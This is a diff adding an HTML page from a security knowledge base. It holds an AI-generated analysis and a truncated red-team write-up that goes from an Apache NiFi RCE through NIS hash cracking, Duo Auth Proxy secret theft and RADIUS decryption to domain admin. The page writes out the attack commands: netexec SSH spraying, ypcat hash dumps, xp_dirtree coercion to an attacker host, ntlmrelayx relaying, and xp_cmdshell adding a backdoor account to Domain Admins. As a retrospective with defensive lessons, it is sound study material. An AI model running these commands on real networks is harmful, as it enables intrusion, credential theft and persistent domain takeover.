@@ -1,0 +1,315 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>红队实战复盘之 从 NIS 与遗留的认证代理到全域控陷 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>红队实战复盘之 从 NIS 与遗留的认证代理到全域控陷</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-11-20
+ · 作者：wsece · <a href="https://xz.aliyun.com/news/93413" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：横向移动、权限提升、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：本文是一次授权红队评估项目的实战复盘，目标环境为典型的企业混合架构——遗留身份体系（NIS）与现代认证体系（Active Directory + Duo MFA + RADIUS 认证代理）长期并存，即文中所述的“旧设备不退役、新系统往上叠”场景。文章核心论点是：每项安全控制单独看均处于开启且正常工作的状态，但各系统之间的信任关系拼接出一条无人设计过的完整攻击路径，最终实现全域控陷（Domain Admin 级别控制）。
+
+时间线：
+1. 初始访问：利用 Apache NiFi API RCE（msf 模块 exploit/multi/http/apache_nifi_processor_rce），因 NiFi 服务进程以 root 运行，直接获得入口主机 root 权限；
+2. 凭据枚举：从 .bash_history 获取 CI 端到端测试（npx cypress run）硬编码口令（对应分析平台前端与 RangerKMS 后台数据库）；从 /etc/fstab 获取一组域凭据；/etc/passwd 中发现 +@ 开头的 NIS 导入用户；
+3. 域内立足：用 fstab 域凭据通过 SMB 认证（nxc smb 192.168.10.10）成功，但该立足点下无通往域管的路径；
+4. NIS 枚举与哈希破解：经 /etc/nsswitch.conf 确认 NIS 被配置为用户数据库后，用 ypwhich、domainname、getent、ypcat 提取 NIS passwd map 哈希，交由密码组离线破解出部分明文口令；
+5. 横向移动：用破解口令批量 SSH 认证（netexec ssh），获得多台 Linux 主机 root 权限；
+6. 高价值主机定位：按主机名推断价值，锁定运行 Duo Auth Proxy 的主机（duoauthProxy），读取 /opt/duoauthproxy/conf/authproxy.cfg 获得域服务账号明文凭据、Duo API 凭据（ikey/skey）、RADIUS 共享密钥（radius_secret_1），并确认 failmode=safe 配置（Duo 侧不可达时仅验 AD 密码即放行）；
+7. 流量解密：tcpdump 抓包导出后结合 RADIUS 共享密钥分析，还原经 Duo Auth Proxy 实时代理的认证交互中的明文凭据，再获一组域凭据；
+8. 权限提升：发现突破点账户可访问多台以域管理员账号运行服务的 SQL Server 实例；用 PowerUpSQL 的 xp_dirtree 强制底层服务账号发起认证，impacket-ntlmrelayx 中继（部分目标因 EPA 保护机制失败，一台成功），经 Get-ADPrincipalGroupMembership 确认中继所得账户确为 Domain Admin；
+9. 持久化与全域控陷：通过 SQL 会话开启 xp_cmdshell，新建域用户 netspi-test 并加入 Domain Admins 组，完成域控陷落并留下后门账户。
+
+攻击原理：
+- Apache NiFi RCE：NiFi 为可视化数据流工具，其处理器内置执行命令功能，经 Web API 调用即可以服务进程身份执行系统命令，本例中进程恰以 root 运行；
+- NIS 遗留信任：NIS（Network Information Service）作为集中式用户数据库向多台主机分发 passwd map，哈希可被任意可查询客户端导出并离线破解，且 NIS 账户口令常与 SSH 复用，形成横向移动跳板；
+- 认证代理凭据集中：Duo Auth Proxy 单机同时持有明文域服务账号口令、Duo 云 API 密钥与 RADIUS 共享密钥，单点失陷即泄露整条认证链凭据；failmode=safe 是可用性优先的取舍，MFA 云服务中断时认证退化为单因素；
+- RADIUS 口令还原（RFC 2865）：User-Password 属性使用共享密钥与 Request Authenticator 经 MD5 计算后异或混淆，并不依赖 TLS；当共享密钥与可抓流量同落一台主机时，字段即可还原为明文——这正是“共享密钥与流量同时落在同一台主机上”的严重性所在；
+- NTLM 中继：xp_dirtree 强制 SQL Server 底层服务账号（以域管理员运行）向攻击者控制的监听端发起 NTLM 认证，ntlmrelayx 将认证转发至 SMB 目标；EPA（Extended Protection for Authentication）可阻断中继，但覆盖不全时存在可乘之机；
+- xp_cmdshell：SQL Server 扩展存储过程，可执行操作系统命令，用于创建域账户并提权入组。
+
+攻击特征：
+- 链式组合攻击：NiFi RCE → 本地凭据收割 → NIS 哈希破解 → SSH 批量横向移动 → 认证代理配置窃取 → RADIUS 流量解密 → NTLM 中继提权 → 域后门账户持久化，环环相扣，任一单项“有价值但不够”，真正起作用的是系统间的信任方式；
+- 遗留与现代体系信任错配：身份在 NIS 与 AD 之间来回切换、认证请求被委托给 authproxy 代理机中转，口令在到达 AD 之前被中转一次，凭据以明文或可还原形态存在于链路多个节点；
+- MFA 绕过并非攻击 MFA 本身：MFA 二验正常工作，但凭据在代理链路中被还原，且 failmode=safe 使 MFA 云端故障时退化为仅验密码；
+- 控制失效模式特殊：所有控制均“开启且正常工作”，失效的是控制的位置（信任放置错误），印证“单项控制到位不等于整体风险可控”；
+- 横向移动特征：依赖口令复用（NIS 破解口令 → 多台 SSH root）与基于主机名的价值推断（duoauthProxy）；
+- 权限提升特征：依赖服务账号过度授权（SQL 实例以域管理员运行）与 EPA 保护覆盖不全；
+- 持久化特征：新建域用户并加入 Domain Admins 组（对应 ATT&amp;CK T1136.002/T1098 类手法），形成长期后门账户；
+- 防御启示：应对认证链路中涉及凭据的节点（认证代理机、共享密钥存放主机、遗留协议边界）进行单独的凭据管理与隔离。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T18:44:32</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">前言
+在最近的一次评估项目中，在拿到初始访问权限后几乎每条提权的路都不可用，老一套的流程没用。思路转向目标周围那些系统，而 MFA 却成为一个突破口。这篇文章模拟多数企业环境，旧设备不退役新系统网上叠的场景，每个单项都符合安全需求，但拼凑出来的路却能走到域控。
+初始权限 root
+初始入口
+Apache NiFi API RCE
+，按道理拿到的是 NiFi 服务进程的身份，但那台机子进程是以 root 运行
+Apache NiFi 是一个可视化配置的数据流程工具，把数据从各种来源系统持续取出来，经过清洗、转换、路由后送进目标系统
+玩法参考
+Apache NiFi 高版本命令执行利用 · 先知社区
+或者用 msf 有模块
+exploit/multi/http/apache_nifi_processor_rce
+，本质上还是调用web页面内置的执行命令功能
+枚举高价值凭据
+1、在
+.bash_history
+拿到一组凭据，对应的 URL 前端是 web（一个分析平台）后台数据库是 RangerKMS。
+npx cypress run
+是端到端测试的自动化调用，为了让 CI 或定时任务能跑，口令被直接写进了命令行。
+2、
+/etc/fstab
+里找的域凭据
+3、
+/etc/passwd
+有些用户名是
++@
+开头的
+域内主机
+使用
+/etc/fstab
+的域凭据 SMB 认证成功
+nxc smb 192.168.10.10 -u &lt;username_fstab&gt; -p &#34;&lt;pwd_fstab&gt;&#34;
+但这组凭据所得到的立足点下，没有途径可以拿域管
+NIS 信息枚举及破解哈希
+回到 linux 机器
+/etc/passwd
+看到部分用户名是
++@
+开头，推测部分用户是从网络位置导入，通过查看
+/etc/nsswitch.conf
+确认 NIS 被配置为用户数据库，则进一步枚举信息。
+ypwhich
+命令拿 NIS 域名
+domainname
+命令拿服务器主机名
+getent
+命令查本地+NIS合并后的 passwd
+ypcat
+命令查 NIS 的passwd map内容
+ypwhich
+domainname
+getent passwd
+ypcat -d &lt;NIS_domain&gt; -h &lt;NIS_SERVER&gt; passwd
+把这些哈希交密码组人员，成功破解部分密码
+多台 root 权限
+使用从 破解NIS哈希 拿到的密码做 ssh 认证，成功拿到多台 linux 主机 root 权限。
+netexec ssh /nis/ssh-servers.txt -u User -p secretpassword2
+主机 duoauthProxy
+太多主机优先从
+主机名
+推测哪台价值的更高，存在一台主机名为
+duoauthProxy
+的主机
+ssh userroot@duoauthProxy.domain.com
+authproxy.cfg
+运行着 Duo Auth Proxy ，配置文件
+authproxy.cfg
+，存在明文凭据、一个域服务账号凭据、radius 服务器秘钥
+cat /opt/duoauthproxy/conf/authproxy.cfg
+[ad_client]
+里
+service_account_password
+，能绑定目录并查询的域账号
+[cloud]
+与
+[radius_server_challenge]
+里
+ikey
+/
+skey
+，Duo 集成的 API 凭据
+[radius_server_challenge]
+里
+radius_secret_1
+，RADIUS 共享密钥
+[radius_server_challenge]
+里
+failmode=safe
+，语义是Duo 侧不可达时，只要主认证（AD）成功即放行。这是可用性优先的取舍：MFA 云服务一断，这道门就变成只验密码
+authproxy.log
+日志里可确认 AD 的认证请求确实通过
+Duo Auth Proxy
+进行了实时代理处理
+wireshark
+1、RADIUS 协议本身看（RFC 2865），
+User-Password
+属性是用共享密钥与 Request Authenticator 做 MD5 计算后异或混淆的，并不依赖 TLS——因此在能抓到流量、又能拿到共享密钥的前提下，字段即可还原。这正是&#34;共享密钥与流量同时落在同一台主机上&#34;这件事的严重性所在。
+tcpdump -w /tmp/packetcap -i ens192
+2、将抓包文件导出，并结合此前发现的 RADIUS 共享密钥进行分析后，认证交互得以解密——经 Duo Auth Proxy 转发的认证请求中，可以看到明文凭据。
+梳理突破点
+一堆 linux 主机的 root 权限
+入口机的
+/etc/fstab
+里找的一个域凭据，但没有途径可以拿域管
+authproxy 里通过抓包拿的一个域凭据
+到这里，几乎已经拿到了机子所有有价值的数据，但常规途径依然没法拿到域管
+突破点在一个不起眼的账户，这个账户能够访问多个 SQL 服务器实例，些实例以域管理员账号运行。
+中继 MSSQL
+PowerShell 中使用 PowerUpSQL 针对 SQL 环境，利用
+xp_dirtree
+强制底层服务账号发起认证：
+Invoke-SQLQuery -Instance &#34;SQL01.domain.com&#34; -Query &#34;EXEC xp_dirtree &#39;\\NetSPIHost\test&#39;;&#34;
+ntlmrelayx
+做中继，其中 某些有 EPA 保护机制失败了，但有一个是 succeed 的
+impacket-ntlmrelayx -smb2support -tf sql-servers.txt -socks
+通过查询进一步确认了转发到的账户确实为域管理员账户
+Get-ADPrincipalGroupMembership sqlda -server domain.com | select samaccountname
+加 DomainAdmin
+在 sql 会话开启 xpcmdshell 新建域用户，加入组 Domian Admins
+xp_cmdshell &#34;net user netspi-test demoP@ss /add /domain /y&#34;
+xp_cmdshell &#34;net group \&#34;domain admins\&#34;  netspi-test /add /domain&#34;
+总结
+这次攻防， 每一环都在按设计运转，凑到一起却拼出一条没人设计过的路。
+NiFi、NIS、配置文件的口令，任何一个单拿出来都只能说有价值但还不够。真正有用的是他们之间的信任的方式：旧协议为了兼容新服务而留下的通道，身份在 NIS 与 AD 之间被来回切换的机制，以及认证的请求被委托给一台 authproxy 代理机器。
+拓展到企业中，旧系统不退役、新控制往上叠这在多数企业很常见，这个案例里相关控制都处于开启且正常工作的状态，但域依然被打穿。 MFA 确实能正常做二验，但口令仍然在到 AD 之前被中转了一次。控制没有失效，是它被放在了错误的位置上。所以，单项控制到位不等于整体风险可控
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
